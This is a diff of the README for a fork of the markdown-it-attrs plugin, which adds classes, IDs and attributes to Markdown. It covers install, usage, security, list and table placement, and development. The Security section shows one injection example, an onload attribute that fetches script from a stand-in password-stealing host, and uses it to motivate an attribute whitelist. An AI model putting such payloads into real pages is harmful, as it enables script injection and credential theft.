@@ -1,15 +1,14 @@
 # @peaceroad/markdown-it-attrs
 
-Add classes, IDs and other HTML attributes to Markdown with `{.class #id key="value"}`.
+[p7d changes and compatibility](./docs/p7d.md) for this fork of [markdown-it-attrs 5.0.1](https://github.com/arve0/markdown-it-attrs).
 
-This fork of [arve0/markdown-it-attrs](https://github.com/arve0/markdown-it-attrs) is based on version 5.0.1. It fixes attribute placement in nested lists, preserves text around attribute groups and handles delimiters inside quoted values. See [Ambiguity](#ambiguity) for examples of which element receives each group.
+Add classes, identifiers and attributes to your markdown with `{.class #identifier attr=value attr2="spaced value"}` curly brackets, similar to [pandoc's header attributes](http://pandoc.org/README.html#extension-header_attributes).
 
-## Contents
-
+# Table of contents <!-- omit in toc -->
 - [Examples](#examples)
 - [Install](#install)
+- [Support](#support)
 - [Usage](#usage)
-- [Browser](#browser)
 - [Security](#security)
 - [Error handling](#error-handling)
 - [Limitations](#limitations)
@@ -19,7 +18,6 @@ This fork of [arve0/markdown-it-attrs](https://github.com/arve0/markdown-it-attr
 - [Custom delimiters](#custom-delimiters)
 - [Development](#development)
 - [License](#license)
-
 ## Examples
 Example input:
 ```md
@@ -80,55 +78,35 @@ Output:
 
 ## Install
 
-Install the plugin alongside its peer dependency, `markdown-it`. For a registry install, specify the prerelease version explicitly.
-
 ```sh
-npm install markdown-it@15.2.0 @peaceroad/markdown-it-attrs@5.0.1-p7d.1
+npm install markdown-it@15.2.1 @peaceroad/markdown-it-attrs@5.0.1-p7d.1
 ```
 
-To try a [locally packed build](#development) in another project, point npm at the archive.
+## Support
 
-```sh
-npm install markdown-it@15.2.0 ./peaceroad-markdown-it-attrs-5.0.1-p7d.1.tgz
-```
+Report fork-specific issues in [peaceroad/markdown-it-attrs](https://github.com/peaceroad/markdown-it-attrs/issues).
 
 ## Usage
 
 ```js
-const MarkdownIt = require('markdown-it');
-const markdownItAttrs = require('@peaceroad/markdown-it-attrs');
+var md = require('markdown-it')();
+var markdownItAttrs = require('@peaceroad/markdown-it-attrs');
 
-const md = new MarkdownIt().use(markdownItAttrs);
-console.log(md.render('# Heading {.green #intro}'));
+md.use(markdownItAttrs, {
+  // optional, these are default options
+  leftDelimiter: '{',
+  rightDelimiter: '}',
+  allowedAttributes: []  // empty array = all attributes are allowed
+});
+
+var src = '# header {.green #id}\nsome text {with=attrs and="attrs with space"}';
+var res = md.render(src);
+
+console.log(res);
 ```
 
-```html
-<h1 class="green" id="intro">Heading</h1>
-```
+[upstream demo on JSFiddle](https://jsfiddle.net/arve0/hwy17omn/)
 
-With ES modules, use default imports.
-
-```js
-import MarkdownIt from 'markdown-it';
-import markdownItAttrs from '@peaceroad/markdown-it-attrs';
-
-const md = new MarkdownIt().use(markdownItAttrs);
-```
-
-The package includes TypeScript declarations for both module formats. They use import attributes and are tested with TypeScript 6.0.3.
-
-## Browser
-
-For a page that uses script tags, copy `dist/browser/markdown-it.umd.min.js` from `markdown-it` 15.2.0 and `markdown-it-attrs.browser.js` from this package next to your HTML file. Load the parser first. The plugin exposes `window.markdownItAttrs`.
-
-```html
-<script src="./markdown-it.umd.min.js"></script>
-<script src="./markdown-it-attrs.browser.js"></script>
-<script>
-  const md = window.markdownit().use(window.markdownItAttrs);
-  console.log(md.render('# Heading {.green #intro}'));
-</script>
-```
 
 ## Security
 A user may insert rogue attributes like this:
@@ -136,7 +114,7 @@ A user may insert rogue attributes like this:
 ![](img.png){onload=fetch('https://imstealingyourpasswords.com/script.js').then(...)}
 ```
 
-For untrusted Markdown, limit the allowed attribute names.
+If security is a concern, use an attribute whitelist:
 
 ```js
 md.use(markdownItAttrs, {
@@ -144,7 +122,7 @@ md.use(markdownItAttrs, {
 });
 ```
 
-This example allows `id`, `class` and names beginning with `regex`.
+Now only `id`, `class` and attributes beginning with `regex` are allowed:
 
 ```md
 text {#red .green regex=allowed onclick=alert('hello')}
@@ -172,7 +150,7 @@ If it throws the error like above, the error propagates out of `md.render()` / `
 otherwise rendering continues as normal.
 
 ## Limitations
-The plugin relies on inline parsing in markdown-it, which means some
+markdown-it-attrs relies on markdown parsing in markdown-it, which means some
 special cases are not possible to fix. Like using `_` outside and inside
 attributes:
 
@@ -198,25 +176,7 @@ Output:
 ```
 
 ## Ambiguity
-When several groups in a paragraph target the same block, only the final group supplies attributes. Earlier groups remain visible as text, even when the final group is on a separate line. To apply several classes, put them in one group, such as `{.one .two}`.
-
-```md
-{.one}
-{.two}
-
-body {.one #first}
-{.two #last}
-```
-
-```html
-<p class="two">{.one}</p>
-<p class="two" id="last">body {.one #first}</p>
-```
-
-Groups targeting different elements still apply separately. For example, `- item {.item}` followed by `{.list}` on the next line styles the `<li>` and its `<ul>` respectively.
-
-An attribute group immediately after an inline element applies to that element.
-
+When class can be applied to both inline or block element, inline element will take precedence:
 ```md
 - list item **bold**{.red}
 ```
@@ -253,7 +213,7 @@ Output:
 </ul>
 ```
 
-An attribute line immediately after a list item applies to the `<ul>` or `<ol>` containing that item. After a nested item, it applies to the child list. After another item at the parent level, it applies to the parent list. To target the outer list directly after the last nested item, leave a blank line before the attributes.
+If you have nested lists, curlys after new lines will apply to the nearest `<ul>` or `<ol>`. You may force it to apply to the outer `<ul>` by adding curly below on a paragraph by its own:
 ```md
 - item
   - nested item {.a}
@@ -273,8 +233,9 @@ Output:
 </ul>
 ```
 
-For a table, leave one blank line and put the attribute group on a line of its own. If the following paragraph spans multiple lines, the usual paragraph rules apply.
+This is not optimal, but what I can do at the momemnt. For further discussion, see https://github.com/arve0/markdown-it-attrs/issues/32.
 
+Similar for tables, attributes must be _two_ new lines below:
 ```md
 header1 | header2
 ------- | -------
@@ -301,8 +262,7 @@ Output:
 </table>
 ```
 
-Use `rowspan` and `colspan` to merge table cells.
-
+Wellformed the table's _rowspan_ and/or _colspan_ attributes, usage sample below:
 ```md
 | A                       | B   | C   | D                |
 | ----------------------- | --- | --- | ---------------- |
@@ -350,8 +310,7 @@ By default, fenced code block attributes are rendered on `<pre>`.
 If you prefer markdown-it's default behavior (attributes on `<code>`), opt out:
 
 ```js
-const MarkdownIt = require('markdown-it');
-const md = new MarkdownIt();
+const md = require('markdown-it')();
 const markdownItAttrs = require('@peaceroad/markdown-it-attrs');
 
 md.use(markdownItAttrs, {
@@ -363,8 +322,7 @@ If you need fully custom output, define your own `fence` renderer. The plugin
 will not override an existing custom `fence` renderer.
 
 ```js
-const MarkdownIt = require('markdown-it');
-const md = new MarkdownIt();
+const md = require('markdown-it')();
 const markdownItAttrs = require('@peaceroad/markdown-it-attrs');
 
 md.renderer.rules.fence = function (tokens, idx, options, env, slf) {
@@ -399,9 +357,11 @@ Output:
 
 Read more about [custom rendering at markdown-it](https://github.com/markdown-it/markdown-it/blob/master/docs/architecture.md#renderer).
 
-## Custom blocks
 
-For block tokens, the plugin reads an attribute group at the end of `token.info`. If your plugin supplies a custom renderer, use `slf.renderAttrs(token)` to include those attributes in the opening tag.
+## Custom blocks
+`markdown-it-attrs` will add attributes to any `token.block == true` with {}-curlies in end of `token.info`. For example, see [markdown-it/rules_block/fence.js](https://github.com/markdown-it/markdown-it/blob/760050edcb7607f70a855c97a087ad287b653d61/lib/rules_block/fence.js#L85) which [stores text after the three backticks in fenced code blocks to `token.info`](https://markdown-it.github.io/#md3=%7B%22source%22%3A%22%60%60%60js%20%7B.red%7D%5Cnfunction%20%28%29%20%7B%7D%5Cn%60%60%60%22%2C%22defaults%22%3A%7B%22html%22%3Afalse%2C%22xhtmlOut%22%3Afalse%2C%22breaks%22%3Afalse%2C%22langPrefix%22%3A%22language-%22%2C%22linkify%22%3Atrue%2C%22typographer%22%3Atrue%2C%22_highlight%22%3Atrue%2C%22_strict%22%3Afalse%2C%22_view%22%3A%22debug%22%7D%7D).
+
+Remember to [render attributes](https://github.com/arve0/markdown-it-attrs/blob/a75102ad571110659ce9545d184aa5658d2b4a06/index.js#L100) if you use a custom renderer.
 
 ## Custom delimiters
 
@@ -427,19 +387,30 @@ as
 ```
 
 ## Development
+Tests are in `test.js`.
 
-The `p7d` branch holds fixes for upstream review. Use `package-p7d` to build and test the scoped package.
-
+Run all tests:
 ```sh
-npm ci
 npm test
-npm pack
 ```
 
-`npm test` runs ESLint, the TypeScript checks and the conversion tests. The tests use markdown-it 15.2.0 and the development dependency `@peaceroad/markdown-it-multimd-table` for headerless tables. Use `replaceDelimiters` in the test suite to exercise `{}`, `[]` and `[[]]`.
+Run particular test:
+```sh
+npm test -- -g "not crash"
+```
 
-`npm pack` rebuilds the browser script and creates a local archive. To rebuild the script alone, run `npm run browser`.
+In tests, use helper function `replaceDelimiters` to make test run with
+different delimiters (`{}`, `[]` and `[[]]`).
+
+For easy access to HTML output in the repository you can use `debug.js`:
+
+```sh
+node debug.js # will print HTML output
+```
+
+Please do **not** submit pull requests with changes in package version or built
+files like browser.js.
 
 ## License
 
-MIT © [Arve Seljebu](https://arve0.github.io/). See [LICENSE](./LICENSE).
+MIT © [Arve Seljebu](http://arve0.github.io/)
